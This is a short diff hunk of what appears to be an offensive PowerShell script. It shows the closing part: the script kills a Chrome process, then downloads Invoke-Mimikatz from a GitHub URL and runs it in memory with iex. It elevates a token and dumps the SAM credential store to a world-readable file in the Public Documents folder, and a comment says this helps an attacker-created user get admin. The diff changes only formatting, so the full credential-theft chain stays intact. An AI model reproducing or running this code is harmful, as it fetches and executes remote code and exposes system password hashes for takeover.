@@ -61,13 +61,13 @@ End Script:
 ``Stop-Process -Id $chromeProcess.Id
 
 
-``#Uses Mimikatz to find the systems credentials and then it exports it to a file that that is public to all users (just in case the user you make has a ``hard time getting admin)
+`` #Uses Mimikatz to find the systems credentials and then it exports it to a file that that is public to all users (just in case the user you make has a hard time getting admin)
 
-``iex (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/dievus/PowerShellForPentesters/main/Tools/Invoke-Mimikatz.ps1')
+`` iex (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/dievus/PowerShellForPentesters/main/Tools/Invoke-Mimikatz.ps1')
 
-``Invoke-Mimikatz -Command token::elevate | out-null
+`` Invoke-Mimikatz -Command token::elevate | out-null
 
-``Invoke-Mimikatz -Command lsadump::sam | Out-File -FilePath C:\Users\Public\Documents\file.txt
+`` Invoke-Mimikatz -Command lsadump::sam | Out-File -FilePath C:\Users\Public\Documents\file.txt
 
 
 
